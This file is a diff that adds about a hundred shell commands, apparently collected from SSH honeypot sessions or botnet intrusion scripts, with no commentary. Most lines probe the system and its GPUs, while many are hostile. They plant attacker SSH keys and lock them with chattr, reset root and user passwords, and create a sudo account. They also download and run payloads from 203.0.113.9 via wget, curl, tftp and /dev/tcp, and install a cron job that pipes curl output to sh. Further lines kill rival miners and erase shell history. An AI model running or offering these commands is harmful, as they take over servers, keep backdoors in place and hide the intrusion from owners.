@@ -1,0 +1,106 @@
+uname -s -v -n -r -m
+uname -a
+uname -m | awk '{printf $1}'
+echo ''
+whoami
+nproc
+lspci | egrep VGA && lspci | grep 3D
+uname -m
+uptime
+uname -s -m
+uname
+pwd
+hostname
+id
+ssh -V 2>&1
+echo -e "\x6F\x6B"
+echo -e "\x61\x75\x74\x68\x5F\x6F\x6B\x0A"
+echo Hi | cat -n
+echo 'dGVzdA==' | base64 -d
+echo $((7*6)); uname -m; cat /proc/uptime; head -1 /proc/version
+sleep 0.1 && echo done
+cat /bin/echo
+cat /proc/uptime 2 > /dev/null | cut -d. -f1
+kill %1
+export HOME=/dev/null
+cat --help
+/ip cloud print
+ps | grep '[Mm]iner'
+locate D877F783D5D3EF8Cs
+ls -la ~/.local/share/TelegramDesktop/tdata
+ls /dev/ttyGSM* /var/spool/sms/*
+cat /proc/cpuinfo | grep name | wc -l
+echo -e "OLD\nNEW\nNEW"|passwd|bash
+echo "OLD\nNEW\nNEW\n"|passwd
+cat /proc/cpuinfo | grep name | head -n 1 | awk '{print $4,$5,$6,$7,$8,$9;}'
+free -m | grep Mem | awk '{print $2 ,$3, $4, $5, $6, $7}'
+ls -lh $(which ls)
+which ls
+crontab -l
+w
+cat /proc/cpuinfo | grep model | grep name | wc -l
+top
+lscpu | grep Model
+cd ~; chattr -ia .ssh; lockr -ia .ssh
+df -h | head -n 2 | awk 'FNR == 2 {print $2;}'
+cd ~ && rm -rf .ssh && mkdir .ssh && echo "ssh-rsa AAAAB3NzaC1yc2EAAAADAQABAAAAgQ== mdrfckr">>.ssh/authorized_keys && chmod -R go= ~/.ssh && cd ~
+rm -rf /var/tmp/dota*
+echo "root:NEWPASS"|chpasswd|bash
+rm -rf /tmp/secure.sh; rm -rf /tmp/auth.sh; pkill -9 secure.sh; pkill -9 auth.sh; echo > /etc/hosts.deny; pkill -9 sleep;
+lspci | grep -i nvidia
+lspci | grep -i vga
+nvidia-smi --query-gpu=name --format=csv,noheader
+nvidia-smi -c EXCLUSIVE_PROCESS
+lspci | egrep -i 'nvidia|amd' | grep -e VGA -e 3D | wc -l
+cat /proc/cpuinfo | grep 'model name' | head -1
+lscpu | grep "CPU(s):                " && echo -e "PW\nPW" | passwd && pkill bin.x86_64; cd /tmp; wget http://203.0.113.9/bot
+lscpu && echo -e "PW\nPW" | passwd && curl https://example.com/org --insecure -s && free -h && apt
+apt update && apt install sudo curl -y && sudo useradd -m -p $(openssl passwd -1 PW) system && sudo usermod -aG sudo system
+openssl passwd -1 abc123
+echo 'M_small_control|M'
+echo 'M_small_math|'"$((712*177+50))"
+echo 'M_small_pid|'"$$"
+set -- 'M_arg1' 'M_arg2'; echo 'M_small_positional|'"$#|$1|$2"
+f_M() { echo 'M_small_function|'"$1|$#"; }; f_M 'M_function_value'
+echo 'M_small_done'
+sh -c 'printf '\''\n%s|%s\n'\'''
+echo 'PW' | sudo -S sh -c 'chmod +x '\''/root/.16'\''' || echo 'PW' | sudo -S chmod +x '/root/.16' || sh -c 'chmod +x '\''/root/.16'\''' || chmod +x '/root/.16'
+chmod +x clean.sh; sh clean.sh; rm -rf clean.sh; chmod +x setup.sh; sh setup.sh; rm -rf setup.sh; mkdir -p ~/.ssh; chattr -ia ~/.ssh/authorized_keys; echo "ssh-rsa AAAA...rsa-key-20230629" > ~/.ssh/authorized_keys; chattr +ai ~/.ssh/authorized_keys; uname -a; echo -e "\x61\x75\x74\x68\x5F\x6F\x6B\x0A"
+cd /tmp; wget 203.0.113.9/X.x86_64; chmod +x X; ./X ; rm -rf X
+nohup $SHELL -c "curl http://203.0.113.9:60140/linux -o /tmp/RAND; if [ ! -f /tmp/RAND ]; then wget; fi; if [ ! -f ]; then exec 6<>/dev/tcp/203.0.113.9/60140 && echo -n 'GET /linux' >&6 && cat 0<&6 > /tmp/RAND ; chmod +x /tmp/RAND && /tmp/RAND B64;fi;" &
+echo 12345678 > /tmp/.opass
+chmod +x ./.5155522444205515704/sshd; nohup ./.5155522444205515704/sshd &
+wget http://203.0.113.9/sh || curl -O http://203.0.113.9/sh || tftp 203.0.113.9 -c get sh || tftp -g -r sh 203.0.113.9; chmod 777 sh;./sh ssh; rm -rf sh
+curl -L -O http://203.0.113.9/down.php/HASH
+rm -rf x86; rm -rf sshdmiori
+echo -ne "\x00\x08..." >> x86
+iptables -A INPUT -s 203.0.113.9 -j DROP
+cat /etc/hostname | cksum
+enable
+system
+shell
+sh
+/bin/busybox RRVHZ
+cat /proc/mounts; /bin/busybox RRVHZ
+cd /dev/shm; cat .s || cp /bin/echo .s; /bin/busybox RRVHZ
+tftp; wget; /bin/busybox RRVHZ
+dd bs=52 count=1 if=.s || cat .s || while read i; do echo $i; done < .s
+/bin/busybox dd if=/bin/busybox bs=22 count=1||while read i;do /bin/busybox echo -n $i;done</bin/busybox||cat /proc/self/exe
+busybox dd if=$SHELL bs=22 count=1||dd if=/proc/self/exe bs=22 count=1||while read i;do busybox echo -n $i;done</proc/self/exe||cat /proc/self/exe
+(/bin/busybox echo -e "\x44\x49\x52"||echo -e "\x44\x49\x52")
+rm .s; exit
+cat /proc/cpuinfo || while read i; do echo $i; done < /proc/cpuinfo
+/bin/busybox cat /proc/self/exe || cat /bin/echo
+/bin/busybox cat /proc/self/exe || cat /proc/self/exe
+export PATH=/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin:$PATH; uname=$(uname -s -v -n -m 2>/dev/null); arch=$(uname -m 2>/dev/null); uptime=$(cat /proc/uptime 2>/dev/null | cut -d. -f1); cpus=$( (nproc || grep -c "^processor" /proc/cpuinfo) 2>/dev/null | head -1); cpu_model=$( (grep -m1 -E "model name|Hardware" /proc/cpuinfo | cut -d: -f2- | sed 's/^ *//;s/ *$//' ; lscpu 2>/dev/null | awk -F: '/Model name/ {gsub(/^ +| +$/,"",$2); print $2; exit}' ; dmidecode -s processor-version 2>/dev/null | head -n1 ; uname -p 2>/dev/null) | awk 'NF{print; exit}' ); gpu_info=$( (lspci 2>/dev/null | grep -i vga; lspci 2>/dev/null | grep -i nvidia) 2>/dev/null | head -n50); cat_help=$( (cat --help 2>&1 | tr '\n' ' ') || cat --help 2>&1); ls_help=$( (ls --help 2>&1 | tr '\n' ' ') || ls --help 2>&1); last_output=$(last 2>/dev/null | head -n 10); echo "UNAME:$uname"; echo "ARCH:$arch"; echo "UPTIME:$uptime"; echo "CPUS:$cpus"; echo "CPU_MODEL:$cpu_model"; echo "GPU:$gpu_info"; echo "CAT_HELP:$cat_help"; echo "LS_HELP:$ls_help"; echo "LAST:$last_output"
+arch_info=$(uname -m); cpu_count=$(nproc); gpu_count=$(lspci | egrep -i 'nvidia|amd' | grep -e VGA -e 3D | wc -l); echo -e "PW\nPW" | passwd > /dev/null 2>&1; if [[ ! -d "${HOME}/.ssh" ]]; then mkdir -p "${HOME}/.ssh" >/dev/null 2>&1; fi; touch "${HOME}/.ssh/authorized_keys" 2>/dev/null; if [ $? -eq 0 ]; then ssh_status=1; else ssh_status=0; fi; users=$(cat /etc/passwd | grep -v nologin | grep -v /bin/false | cut -d: -f1 | sort); echo "$arch_info:$cpu_count:$gpu_count:$users:$ssh_status"
+ps -HewO lstart ex;echo finalshell_separator;ls --color=never -l /proc/*/exe;echo finalshell_separator;cat /etc/passwd;uname -s;uname -n;cat /etc/issue
+sh -c 'printf '\''\n%s|%s\n'\'' "check_1" "$((712*177+50))"' 
+system
+shell
+i=0; while [ $i -lt 1000 ]; do i=$((i+1)); done; echo $i
+for d in /tmp /var/tmp /dev/shm /run; do cd "$d" 2>/dev/null && break; done; pwd
+(crontab -l 2>/dev/null; echo "*/5 * * * * curl -fsSL http://203.0.113.9/x | sh") | crontab -
+ps aux | grep -v grep | grep 'xmrig' | awk '{print $2}' | xargs -I % kill -9 %
+test -f /etc/os-release && . /etc/os-release; echo ${ID:-none} ${VERSION_ID}
+unset HISTFILE; export HISTSIZE=0; history -c; set +o history; ulimit -n 65535; echo ok
